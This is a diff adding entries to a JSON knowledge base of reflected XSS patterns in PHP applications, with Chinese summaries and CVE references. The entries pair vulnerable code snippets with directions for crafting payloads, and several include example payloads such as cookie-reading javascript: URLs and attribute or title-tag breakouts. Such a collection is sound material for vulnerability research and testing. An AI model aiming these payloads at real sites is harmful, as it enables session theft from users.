@@ -6,10 +6,14 @@
       "数据库错误",
       "Twig",
       "raw",
-      "事件处理器"
+      "事件处理器",
+      "PHP",
+      "PostgreSQL",
+      "类型错误分支"
     ],
     "trigger_conditions": [
-      "<div>{{ item.message | raw }}</div>"
+      "<div>{{ item.message | raw }}</div>",
+      "self::$miniLog->error(self::$engine->errorMessage(self::$link), ['sql' => $sql]);"
     ],
     "example_code": "<svg onload=alert(document.domain)>",
     "sources": [
@@ -286,6 +290,1175 @@
     "sources": [
       "https://cveawg.mitre.org/api/cve/CVE-2026-41200",
       "https://github.com/NUWCDIVNPT/stig-manager/security/advisories/GHSA-wg33-j3rv-jq72"
+    ]
+  },
+  {
+    "id": "XSS-KB-0031",
+    "summary": "PHP 同一组件同时处理图片 URL 与说明文字时，清理 caption 不会使独立的 image URL 安全；若 images[] 的元素原样进入 href，浏览器仍可执行脚本协议。适用于图库编辑后的链接生成；payload 应放在 URL 数组元素而非被 cleanText() 处理的说明文字中，优先测试 javascript: 导航而不依赖标签注入，并保留编辑权限与点击链接的条件。",
+    "tags": [
+      "PHP",
+      "数组输入",
+      "并行字段",
+      "cleanText",
+      "净化对象不一致",
+      "href",
+      "javascript协议"
+    ],
+    "trigger_conditions": [
+      "foreach($_POST['images'] as $i => $image ){",
+      "\\gp\\tool\\Files::cleanText($caption);",
+      "href=\"'.$image.'\""
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2025-71164",
+      "https://www.vulncheck.com/advisories/typesetter-cms-reflected-xss-via-editing-php",
+      "https://github.com/Typesetter/Typesetter/issues/706",
+      "https://github.com/Typesetter/Typesetter/blob/v5.1/include/tool/Editing.php#L1098-L1107"
+    ]
+  },
+  {
+    "id": "XSS-KB-0032",
+    "summary": "PHP 文件处理库在文件查找失败时把调用方传入的文件名拼入错误消息，且 DisplayError 打开时在非 CLI 分支直接 echo 为 HTML，调用方可控文件名会成为反射入口。适用于 Web 接口包装 ZIP 读取功能；payload 应携带不存在文件名及 HTML 标签以进入错误分支，并验证显示开关、PHP SAPI 与响应 Content-Type，不能由 CLI 错误输出推断浏览器漏洞。",
+    "tags": [
+      "PHP",
+      "文件名",
+      "RaiseError",
+      "错误分支",
+      "DisplayError",
+      "PHP_SAPI",
+      "HTML正文"
+    ],
+    "trigger_conditions": [
+      "\tfunction RaiseError($Msg) {\n\t\tif ($this->DisplayError) {\n\t\t\tif (PHP_SAPI==='cli') {\n\t\t\t\techo get_class($this).' ERROR with the zip archive: '.$Msg.\"\\r\\n\";\n\t\t\t} else {\n\t\t\t\techo '<strong>'.get_class($this).' ERROR with the zip archive:</strong> '.$Msg.'<br>'.\"\\r\\n\";\n\t\t\t}\n\t\t}\n\t\t$this->Error = $Msg;\n\t\treturn false;\n\t}"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2025-65465",
+      "https://github.com/Skrol29/tbszip/releases/tag/v2.18",
+      "https://gist.github.com/Y-T-T/ad9d05bee5f1fd4569fa5e89583d7304",
+      "https://github.com/Skrol29/tbszip/blob/v2.17/tbszip.php#L213-L222"
+    ]
+  },
+  {
+    "id": "XSS-KB-0033",
+    "summary": "PHP 解码 Base64 JSON 后把不同字段作为动态 JavaScript 标识符直接输出，而校验函数名时误用模块变量、正则又只匹配局部字母时，一个合法模块值即可掩护另一字段的恶意内容。适用于跨窗口调用等内联 script 动态拼接；payload 方向为模块字段保留可通过匹配的字母、函数字段携带 script 结束标签，再整体 JSON/Base64 编码。其他参数使用 json_encode 不会保护这些单独直接 echo 的字段。",
+    "tags": [
+      "PHP",
+      "Base64解码",
+      "json_decode",
+      "preg_match",
+      "校验错误变量",
+      "非锚定正则",
+      "动态JS标识符",
+      "script闭合"
+    ],
+    "trigger_conditions": [
+      "$funcParams = json_decode(base64_decode($_REQUEST['f']),true);",
+      "$module = isset($m) && preg_match('/[a-z]+/', $m) ? $m : '';",
+      "$function = isset($f) && preg_match('/[a-z]+/i', $m) ? $f : '';",
+      "win.GO.<?php echo $module; ?>.<?php echo $function; ?>.call(this, <?php echo json_encode($funcParams); ?>);"
+    ],
+    "example_code": "http://localhost/?r=external/index&f=eyJtIjoieCIsImYiOiI8L3NjcmlwdD48c2NyaXB0PmFsZXJ0KDEpPC9zY3JpcHQ%2BIiwicCI6W119",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-30238",
+      "https://github.com/Intermesh/groupoffice/security/advisories/GHSA-7p2f-c33m-rv5v"
+    ]
+  },
+  {
+    "id": "XSS-KB-0034",
+    "summary": "PHP 对回跳 URL 只调用 strip_tags() 时，去除尖括号标签并不限制 URL 协议；不含 HTML 标签的 javascript: 仍会被存入会话并在后续 href 导航中执行。适用于登录后返回或继续链接；payload 应直接使用不含尖括号的脚本协议，并保留后续点击条件，而不是继续堆叠会被删除的 script 标签。协议相对外站 URL 只是开放重定向，不自动等同于 XSS。",
+    "tags": [
+      "PHP",
+      "strip_tags",
+      "标签过滤",
+      "URL协议缺口",
+      "会话回跳URL",
+      "href",
+      "javascript协议"
+    ],
+    "trigger_conditions": [
+      "parent::setReturnUrl(strip_tags($url));"
+    ],
+    "example_code": "javascript:alert(document.cookie)",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-31859",
+      "https://github.com/craftcms/cms/security/advisories/GHSA-fvwq-45qv-xvhv"
+    ]
+  },
+  {
+    "id": "XSS-KB-0035",
+    "summary": "PHP 列表页把 $_REQUEST 中的搜索词直接写入分页 href 时，只有记录数超过分页阈值、生成翻页控件后才暴露属性注入。适用于列表为空或仅一页时看似安全的搜索路径；payload 方向是先准备足够记录进入分页分支，再给搜索词注入引号闭合与 HTML 标签，并使用具备页面访问权限的会话。不能只在空数据库或第一页无分页控件时判断安全。",
+    "tags": [
+      "PHP",
+      "$_REQUEST",
+      "分页阈值",
+      "记录数量分支",
+      "href",
+      "引号闭合"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-30882",
+      "https://github.com/chamilo/chamilo-lms/security/advisories/GHSA-qg5f-gq95-9vhq"
+    ]
+  },
+  {
+    "id": "XSS-KB-0036",
+    "summary": "PHP 在服务器密码比较路径净化输入，却在认证失败模板重新读取原始请求值并拼入属性字符串时，验证路径的处理不会保护显示路径。适用于带解锁输入框的禁止访问页或警告页；payload 应故意保持密码不匹配以进入回显分支，闭合 value 后加入 autofocus/onfocus 等事件属性，并核对全局过滤器是否覆盖该字段。",
+    "tags": [
+      "PHP",
+      "认证失败分支",
+      "原始请求重读",
+      "净化分支不一致",
+      "属性字符串拼接",
+      "autofocus",
+      "onfocus"
+    ],
+    "trigger_conditions": [
+      "$value = $_REQUEST['unlockPassword'];",
+      "echo getInputPassword('unlockPassword', 'class=\"form-control\" value=\"' . $value . '\"', __('Unlock Password'));",
+      "<input id=\"<?php echo $id; ?>\" name=\"<?php echo $id; ?>\" type=\"password\" placeholder=\"<?php echo $placeholder; ?>\" <?php echo $attributes; ?>>"
+    ],
+    "example_code": "https://target.com/channel/someuser?unlockPassword=\" autofocus onfocus=\"alert(document.cookie)",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-33499",
+      "https://github.com/WWBN/AVideo/security/advisories/GHSA-7292-w8qp-mhq2"
+    ]
+  },
+  {
+    "id": "XSS-KB-0037",
+    "summary": "PHP 在查找失败或记录缺失分支把原始请求值嵌入错误消息，再把消息作为 HTML 正文输出；即使数据库查询使用整数化变量，错误分支重读原始超全局变量仍可注入。适用于公开退货表单、详情页空结果等回显；payload 应满足必填项并使查找失败，在错误文本中放入可解析的 HTML 事件标签。",
+    "tags": [
+      "PHP",
+      "错误分支",
+      "数据库查询失败",
+      "原始请求重读",
+      "HTML正文",
+      "无输出编码",
+      "事件标签"
+    ],
+    "trigger_conditions": [
+      "sprintf(__('Order %s not found!'), $customer_order_id);",
+      "echo($message);",
+      "print \"<CENTER><H3>No data for Ticket # {$_GET['ticket_id']} </H3>\";",
+      "$project_id = urldecode($_GET[\"project\"]);",
+      "Messages(\"PROJECT ID NOT FOUND! (\" . $project_id . \")\");",
+      "$messages .= \"\\n-- \" . $content . \"<br />\";",
+      "return \"<pre>\" . $messages . \"</pre>\";",
+      "$type = rex_get('type', 'string');\nthrow new rex_api_exception(sprintf('metainfo type \"%s\" does not have default field.', $type));",
+      "return '<div class=\"' . $cssClassMessage . '\">' . $message . '</div>';",
+      "$function = rex_request('function', 'string');\nthrow new rex_api_exception('Unknown package function \"' . $function . '\"!');"
+    ],
+    "example_code": "\"><img src=x onerror=alert(document.domain)>",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-45622",
+      "https://github.com/givanz/Vvveb/security/advisories/GHSA-3xwm-8f6m-cfc6",
+      "https://github.com/openises/tickets/blob/6cdc329/single.php#L81",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-35008",
+      "https://www.vulncheck.com/advisories/open-ises-tickets-reflected-xss-via-single-php-ticket-id-parameter",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-34417",
+      "https://www.vulncheck.com/advisories/oscal-gui-reflected-xss-via-project-parameter-in-oscal-forms-php",
+      "https://github.com/brian-ruf/OSCAL-GUI/tree/c989c4b/webroot",
+      "https://gist.github.com/cyberinforepo/5a8d369a005826b6b42bfeed9607c2dd",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-117537",
+      "https://github.com/redaxo/core/security/advisories/GHSA-m662-8jrj-cw6v",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-117538",
+      "https://github.com/redaxo/core/security/advisories/GHSA-xq4j-g85q-wf97",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-75586",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/522bdd65-8077-4cd4-800a-e6ef9a982d33?source=cve"
+    ]
+  },
+  {
+    "id": "XSS-KB-0038",
+    "summary": "PHP 把页脚脚本缓冲区存入 $_REQUEST 并在页脚模板直接逐项 print，导致同名请求参数可伪装内部脚本列表；当错误页也加载该页脚时，可通过 footerScripts 数组参数注入脚本标记。适用于请求参数与内部模板状态共用超全局命名空间的页面；payload 方向为构造数组形态的同名参数并触发包含页脚的页面。",
+    "tags": [
+      "PHP",
+      "$_REQUEST",
+      "变量命名冲突",
+      "页脚模板",
+      "脚本缓冲区",
+      "HTML脚本上下文",
+      "数组参数"
+    ],
+    "trigger_conditions": [
+      "$_REQUEST[\"footerScripts\"][$scriptHash] = $script;",
+      "if (isset($_REQUEST[\"footerScripts\"])) {",
+      "foreach ($_REQUEST[\"footerScripts\"] as $script) {",
+      "print $script . \"\\n\";"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-34951",
+      "https://github.com/forceworkbench/forceworkbench/security/advisories/GHSA-j94x-h584-rjf9",
+      "https://github.com/forceworkbench/forceworkbench/blob/53.0.0/workbench/shared.php#L218-L221",
+      "https://github.com/forceworkbench/forceworkbench/blob/53.0.0/workbench/footer.php#L26-L31"
+    ]
+  },
+  {
+    "id": "XSS-KB-0039",
+    "summary": "PHP 的 AJAX 配置接口用 JSON 编码用户数组值，却把结果包在 HTML 注释中并以 text/html 返回；JSON 编码不等于 HTML 编码，直接打开响应时尖括号可能按 HTML 解析。适用于本应为 application/json 的可访问接口；payload 应置于字符串型数组元素，测试能越出注释边界的 HTML/脚本片段，并确认响应 MIME 与 nonce 获取条件。 同机制也包括直接 echo json_encode() 而未设置 JSON MIME 的公开 AJAX 路径；应先确认实际响应 Content-Type，再考虑浏览器 HTML 解析。",
+    "tags": [
+      "PHP",
+      "wp_json_encode",
+      "JSON到HTML",
+      "text/html",
+      "HTML注释",
+      "AJAX",
+      "数组元素",
+      "MIME混淆",
+      "直接echo JSON",
+      "AJAX默认MIME"
+    ],
+    "trigger_conditions": [
+      "$result['selectedFilter'] = $data['args']['filterFormArray'];",
+      "echo json_encode($result);"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-4406",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/4126d452-65a9-48f5-a3f5-5be1b8fff80c?source=cve",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-11603",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/e25ef117-72c4-4696-9248-5caa937b47e9?source=cve",
+      "https://downloads.wordpress.org/plugin/product-filter-widget-for-elementor.1.0.6.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0040",
+    "summary": "PHP 分页器把整个 $_GET 交给 array_merge() 与 http_build_query()，随后直接拼到双引号 href 属性。该函数编码查询值但不保证任意参数键对 HTML 属性安全；适用于保留任意查询参数的分页链接。payload 应放在参数名而非参数值中，使用双引号结束 href，再接可触发的 HTML 事件元素。",
+    "tags": [
+      "PHP",
+      "array_merge",
+      "http_build_query",
+      "参数键变异",
+      "URL编码非HTML编码",
+      "href",
+      "双引号属性闭合"
+    ],
+    "trigger_conditions": [
+      "echo '<a href=\"?' . http_build_query(array_merge($_GET, ['page' => $i]))\n    . '\" class=\"mx-1 px-4 py-2 border ' . $isActive . ' rounded\">' . $i . '</a>';"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-32893",
+      "https://github.com/chamilo/chamilo-lms/security/advisories/GHSA-37jh-g64j-88mc"
+    ]
+  },
+  {
+    "id": "XSS-KB-0041",
+    "summary": "PHP 从当前 URL 路径生成页面地址，随后用 str_replace() 将其替入 JavaScript 优化器模板；URL 构造保证地址形态，不保证 JavaScript 字符串边界。适用于输出缓冲或页面画像器把请求路径写入内联脚本的分支；payload 应置于路径中，按实际 JS 引号/模板边界构造逃逸，并确保画像器启用。",
+    "tags": [
+      "PHP",
+      "get_current_url",
+      "str_replace",
+      "URL路径",
+      "JavaScript字符串",
+      "模板替换",
+      "输出缓冲"
+    ],
+    "trigger_conditions": [
+      "$hmac = wp_hash( $profile_id . $time . $this->get_current_url(), 'nonce' );",
+      "$js_optimizer = str_replace(",
+      "[ Profile::PLACEHOLDER, Profile::PLACEHOLDER_MISSING, Profile::PLACEHOLDER_TIME, Profile::PLACEHOLDER_HMAC, Profile::PLACEHOLDER_URL ],",
+      "[ $profile_id, implode( ',', $missing ), strval( $time ), $hmac, $this->get_current_url() ],",
+      "$js_optimizer",
+      "$html = str_replace( Optml_Admin::get_optimizer_script( true ), $js_optimizer, $html );",
+      "private function get_current_url() {",
+      "return home_url( add_query_arg( [], $wp->request ) );"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-5226",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/112cea93-fa4b-4692-8c8b-e74255f61939?source=cve",
+      "https://downloads.wordpress.org/plugin/optimole-wp.4.2.3.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0042",
+    "summary": "PHP 把用户可改写的 cookie 值用于页面问候或会话提示并在强制登出前输出原始 HTML；后续会话拒绝不阻止浏览器先解析已发送的标记。适用于登录状态改变时仍渲染原 cookie 的页面；payload 应置于 cookie 字段，使用能在页面解析阶段执行的 HTML/脚本标记，并观察响应与跳转顺序。",
+    "tags": [
+      "PHP",
+      "cookie",
+      "会话退出",
+      "先输出后跳转",
+      "HTML正文",
+      "无输出编码"
+    ],
+    "trigger_conditions": [],
+    "example_code": "<script>alert(window.origin)</script>",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-27964",
+      "https://github.com/NeoRazorX/facturascripts/security/advisories/GHSA-gq5c-rw37-g46c"
+    ]
+  },
+  {
+    "id": "XSS-KB-0043",
+    "summary": "PHP 将 $_SERVER['PHP_SELF'] 原样拼入 form action 或 a href；PATH_INFO 可成为该变量的一部分，因而页面路径本身可打破属性边界。适用于插件管理页自提交表单与返回链接；payload 应追加到脚本路径并用匹配引号闭合属性，再注入事件属性或 HTML 标签，不应只测试查询参数。",
+    "tags": [
+      "PHP",
+      "PHP_SELF",
+      "PATH_INFO",
+      "form action",
+      "href",
+      "属性闭合",
+      "路径载荷"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-8626",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/7df7f541-b8aa-46fa-bfca-b333beea27f9?source=cve",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-8627",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/605c6c53-6920-42ba-8784-b3a186bbf821?source=cve"
+    ]
+  },
+  {
+    "id": "XSS-KB-0044",
+    "summary": "PHP 把原始请求值直接插入脚本单引号字符串，或插入双引号 HTML 事件处理器内的 JavaScript URL 字符串；数据库查询对另一变量的整数化不保护模板中的原始值。适用于弹窗、地图、表单回填脚本；payload 应按内外两层引号选择闭合字符，或构造脚本块/事件属性逃逸，并满足页面分支条件。",
+    "tags": [
+      "PHP",
+      "原始超全局变量",
+      "JavaScript字符串",
+      "内联事件处理器",
+      "引号闭合",
+      "跨上下文",
+      "strip_tags不转义JS引号"
+    ],
+    "trigger_conditions": [
+      "<SPAN id='edit_but' class='plain' style='float: right; vertical-align: middle; display: inline-block; width: 100px;;' onMouseover='do_hover(this.id);' onMouseout='do_plain(this.id);' onClick='window.opener.parent.frames[\"main\"].location=\"?func=responder&edit=true&id&id=<?php print $_GET['id'];?>\";'><SPAN STYLE='float: left;'><?php print get_text(\"Edit\");?></SPAN><IMG STYLE='float: right;' SRC='./images/edit_small.png' BORDER=0></SPAN>",
+      "var theId = '<?php print $_GET['ticket_id'];?>';",
+      "var theId = '<?php print $_POST['ticket_id'];?>';",
+      "<a onclick=\"remove_ezform('remove', '<?php echo $_REQUEST[\"id\"];?>', '<?php echo $dataFormMain[\"tablename\"];?>');\" class=\"btn btn-info\" style=\"color:white;\"><li class=\"fa fa-trash-o\"></li> Delete Record</a>",
+      "$script = \"zoneManagement('oscal-content.php?mode=open&project=\" . $_GET[\"project\"] . \"')\";",
+      "<body onload=\"<?= $script ?>\">",
+      "var currentTab = '<?php print get_nfilter_request_var('tab');?>';",
+      "init_typeoffields('<?php echo GETPOST('type', 'alpha'); ?>');",
+      "$pagetitle[] = $instance;",
+      "$pagetitle[] = $vars['vmid'];",
+      "$html .= \"<script type=\\\"text/javascript\\\">\\ndocument.title = '$title';\\n</script>\";",
+      "<div style=\"display: inline-block;cursor: pointer;<?php if (in_array($type, $selectedTypes)) echo 'font-weight:bold';?>\" role=\"button\" tabindex=\"0\" aria-label=\"<?php echo __('Toggle histogram');?>\" title=\"<?php echo __('Toggle histogram');?>\" onClick='toggleHistogramType(\"<?php echo h($type); ?>\", [<?php foreach ($selectedTypes as $t) echo '\"' . $t . '\", ' ?>]);'><?php echo h($type);?></div>",
+      "self::$request_uri = \\add_query_arg( '', '' );"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-35007",
+      "https://www.vulncheck.com/advisories/open-ises-tickets-reflected-xss-via-single-unit-php-id-parameter",
+      "https://github.com/openises/tickets/blob/6cdc329/single_unit.php#L57",
+      "https://github.com/openises/tickets/blob/6cdc329/patient_JF.php#L212",
+      "https://github.com/openises/tickets/blob/6cdc329/add_nm.php#L347",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-35010",
+      "https://www.vulncheck.com/advisories/open-ises-tickets-reflected-xss-via-patient-jf-php-ticket-id-parameter",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-48214",
+      "https://www.vulncheck.com/advisories/open-ises-tickets-reflected-xss-via-add-nm-php-ticket-id-parameter",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-38579",
+      "https://github.com/theemperorspath/advisories/blob/main/2026/CVE-2026-38579.md",
+      "https://github.com/damasac/thaipalliative_lte/blob/57b57630fb403eba524533062ef5244e9b7c4380/substudy/ezform.php",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-34416",
+      "https://www.vulncheck.com/advisories/oscal-gui-reflected-xss-via-project-parameter-in-oscal-php",
+      "https://github.com/brian-ruf/OSCAL-GUI/tree/c989c4b/webroot",
+      "https://gist.github.com/cyberinforepo/5a8d369a005826b6b42bfeed9607c2dd",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-39900",
+      "https://github.com/Cacti/cacti/security/advisories/GHSA-34rf-frc3-v48r",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17013",
+      "https://wpscan.com/vulnerability/1b5b84f0-9e76-47db-9f27-92f6c2ae4f6f/",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-71503",
+      "https://github.com/Dolibarr/dolibarr/commit/3094b0aa3b500ff51020b660a7e66ffcb9d1cd91",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-45694",
+      "https://github.com/librenms/librenms/security/advisories/GHSA-jmqm-f8q4-v7wx",
+      "https://github.com/librenms/librenms/blob/26.4.0/includes/html/pages/apps/proxmox.inc.php#L38-L42",
+      "https://github.com/librenms/librenms/blob/26.4.0/app/Http/Controllers/LegacyController.php#L75",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-95661",
+      "https://github.com/MISP/MISP/commit/95b8f21f6",
+      "https://github.com/MISP/MISP/commit/95b8f21f6.patch",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-92826",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/a9295e78-b45d-4738-b14e-1a16d5915920?source=cve",
+      "https://plugins.trac.wordpress.org/browser/ewww-image-optimizer/tags/8.7.7/classes/class-base.php#L269",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-111948",
+      "https://wpscan.com/vulnerability/c47a205d-3413-4835-a852-05ea8609802a/"
+    ]
+  },
+  {
+    "id": "XSS-KB-0045",
+    "summary": "PHP 把本应是坐标或工单号的请求值作为未加引号的 JavaScript 数值表达式输出；仅在 SQL 使用整数参数或后续分支转换类型不足以保护前面的脚本 sink。适用于地图坐标和弹窗脚本；payload 应作为 JS 表达式或语句扩展数值位置，而不是仅测试 HTML 标签闭合。",
+    "tags": [
+      "PHP",
+      "数值参数",
+      "JavaScript表达式",
+      "未加引号",
+      "类型校验缺失",
+      "坐标",
+      "工单号"
+    ],
+    "trigger_conditions": [
+      "var lat = <?php print $_GET['thelat'];?>;",
+      "var lng =  <?php print $_GET['thelng'];?>;",
+      "var tick_id = <?php print $tik_id;?>;"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-35013",
+      "https://www.vulncheck.com/advisories/open-ises-tickets-reflected-xss-via-street-view-php-thelat-and-thelng-parameters",
+      "https://github.com/openises/tickets/blob/6cdc329/street_view.php#L40",
+      "https://github.com/openises/tickets/blob/6cdc329/street_view.php#L41",
+      "https://github.com/openises/tickets/blob/6cdc329/do_unit_mail.php#L208",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-35015",
+      "https://www.vulncheck.com/advisories/open-ises-tickets-reflected-xss-via-do-unit-mail-php-the-ticket-parameter"
+    ]
+  },
+  {
+    "id": "XSS-KB-0046",
+    "summary": "PHP 预览接口先对 GET 短代码做 stripslashes()，再把 do_shortcode() 的返回值直接 echo；当输入不匹配有效短代码时，该函数保留原 HTML，短代码解析不构成净化。适用于登录后可访问的预览/AJAX 端点；payload 应使用非短代码形态的 HTML 事件元素，并满足该端点的登录门槛。",
+    "tags": [
+      "PHP",
+      "stripslashes",
+      "do_shortcode",
+      "无效短代码原样返回",
+      "HTML正文",
+      "预览接口"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-3481",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/66950509-ce2a-42fe-a8b2-2a92a1b573c3?source=cve"
+    ]
+  },
+  {
+    "id": "XSS-KB-0047",
+    "summary": "PHP 目录列表把当前路径原样写入 <title>，同时写入面包屑 href；title 是原始文本元素，payload 可先闭合 </title> 再注入脚本标签，不能只测属性注入。适用于以目录参数回显当前位置的文件浏览器；另一 href sink 应按属性引号分别核对。",
+    "tags": [
+      "PHP",
+      "目录参数",
+      "title原始文本元素",
+      "标签闭合",
+      "面包屑",
+      "href"
+    ],
+    "trigger_conditions": [
+      "Directory Listing of <?php echo $data['currentPath'] . $this->config['pageTitle']; ?>",
+      "<a href=\"?dir=<?php echo $url; ?>\">"
+    ],
+    "example_code": "/index.php?dir=</title><script>alert(1)</script><title>",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-25557",
+      "https://www.vulncheck.com/advisories/evoluted-php-directory-listing-script-reflected-xss-via-dir-parameter",
+      "https://gist.github.com/cyberinforepo/d62cf53ef42ff703ca67792d49bf6780"
+    ]
+  },
+  {
+    "id": "XSS-KB-0048",
+    "summary": "PHP 模板用 h()/HTML 实体编码包住 onclick 属性内的单引号 JavaScript 字符串；浏览器先解析并实体解码属性，再编译 JavaScript，故编码出的引号会重新成为 JS 定界符。适用于内联事件处理器嵌套 JS 字符串的模板；payload 应使属性层安全通过、在 JS 层以单引号闭合并接语句。",
+    "tags": [
+      "PHP",
+      "HTML实体编码",
+      "浏览器属性解码",
+      "onclick",
+      "JavaScript字符串",
+      "单引号闭合",
+      "双层上下文"
+    ],
+    "trigger_conditions": [
+      "<button class=\"btn btn-default beta-advanced-filter-button\" onclick=\"getPopup('<?= h($urlparams) ?>', 'events', 'filterEventIndex')\">"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-54395",
+      "https://github.com/MISP/MISP/commit/b865deb036ca82dab272be260798f562034ba9ae"
+    ]
+  },
+  {
+    "id": "XSS-KB-0049",
+    "summary": "PHP AJAX 处理器把 js_args 合并到已存配置，白名单循环遇到非法键只 continue 而未 unset，之后把该键当作 HTML 标签名输出；esc_attr() 用于动态标签名不能阻止空格形成新属性。适用于可覆盖配置的日历/组件渲染；payload 应放在标签名字段，构造合法标签名后附事件属性，并满足组件数据渲染条件。",
+    "tags": [
+      "PHP",
+      "array_merge",
+      "白名单continue未删除",
+      "wp_kses_post",
+      "esc_attr误用于标签名",
+      "动态标签",
+      "事件属性"
+    ],
+    "trigger_conditions": [
+      "if (is_array($args) && is_array($js_args)) { $args = array_merge($args, $js_args); }",
+      "if (!in_array($key, array_keys($valid_atts))) { continue; }",
+      "<<?php echo esc_attr($args['htmltagtitle']); ?> class=\"ics-calendar-title\"><?php echo wp_kses_post($ics_data['title'] ?: ''); ?></<?php echo esc_attr($args['htmltagtitle']); ?>>"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-9838",
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/a4d91b01-5034-42b5-857f-c66c875dd562?source=cve",
+      "https://downloads.wordpress.org/plugin/ics-calendar.12.0.8.4.zip"
+    ]
+  },
+  {
+    "id": "XSS-KB-0050",
+    "summary": "PHP 分页链接把搜索词直接拼入 href；随后页面布局重组器用正则提取所有内联 <script> 并搬到页尾，令原先借属性闭合注入的脚本成为独立可执行块。适用于输出缓冲后的 HTML 重排；payload 应同时满足搜索结果与分页令牌门槛，先闭合属性再加入脚本元素，并检查重排后的最终响应。",
+    "tags": [
+      "PHP",
+      "href原样拼接",
+      "分页条件",
+      "搜索结果门槛",
+      "HTML重组",
+      "正则提取script",
+      "脚本搬移"
+    ],
+    "trigger_conditions": [
+      "<a href=\"<?php echo \"{$global['webSiteRootURL']}page/\".($_GET['page']-1).\"?pageToken={$object->prevPageToken}&search=\".(@$_GET['search']); ?>\" class=\"btn btn-primary btn-sm pull-left\">",
+      "if (!empty($video)) {",
+      "preg_match_all('/(<script[^>]*>.+<\\/script>)/Usi', $html, $matches);"
+    ],
+    "example_code": "https://avideo.example/?search=video%22%3E%3Cscript%3Ealert(1337)%3C%2Fscript%3E&page=2",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-50182",
+      "https://github.com/WWBN/AVideo/security/advisories/GHSA-hgjh-6wj8-gcgf",
+      "https://github.com/WWBN/AVideo/tree/122b1848173d976f3e104269d27fa41f055441f1/plugin"
+    ]
+  },
+  {
+    "id": "XSS-KB-0051",
+    "summary": "PHP 把 GET 参数先做 addslashes() 甚至重复处理，再放入 HTML 双引号 value；反斜杠是 SQL/字符串转义，不是 HTML 属性转义，浏览器仍将被反斜杠前缀的双引号当作属性边界。适用于共用数据库输入函数的后台搜索回填；payload 应以双引号退出 value，再加入可解析的 HTML 标签。",
+    "tags": [
+      "PHP",
+      "addslashes",
+      "重复反斜杠转义",
+      "HTML属性",
+      "input value",
+      "引号闭合"
+    ],
+    "trigger_conditions": [
+      "function getStrVar($var, $var_default = '') {\n    $str = isset($_GET[$var]) ? addslashes(trim($_GET[$var])) : '';\n    return $str ? addslashes(trim($str)) : $var_default;\n}",
+      "$keyword = Input::getStrVar('keyword');",
+      "<input type=\"text\" name=\"keyword\" value=\"<?= $keyword ?>\" class=\"form-control m-1 small\" placeholder=\"Search by email or nickname...\">"
+    ],
+    "example_code": "GET /admin/user.php?keyword=\"><script>alert(document.cookie)</script>",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-46686",
+      "https://github.com/emlog/emlog/security/advisories/GHSA-3h87-c3m2-jpj9"
+    ]
+  },
+  {
+    "id": "XSS-KB-0052",
+    "summary": "PHP SSO 分支在 SAML 消息解析和客户端查找之前没有内层异常处理，攻击者可控的 Issuer/库参数进入异常文字，最外层 catch 直接 echo 为默认 HTML 响应。适用于认证错误页及第三方解析库异常传播；payload 应在能进入解析器的 SAML 字段中构造 HTML 片段，满足启用 SSO 的前提，并区分模拟与真实运行。",
+    "tags": [
+      "PHP",
+      "SAML",
+      "Issuer",
+      "异常传播",
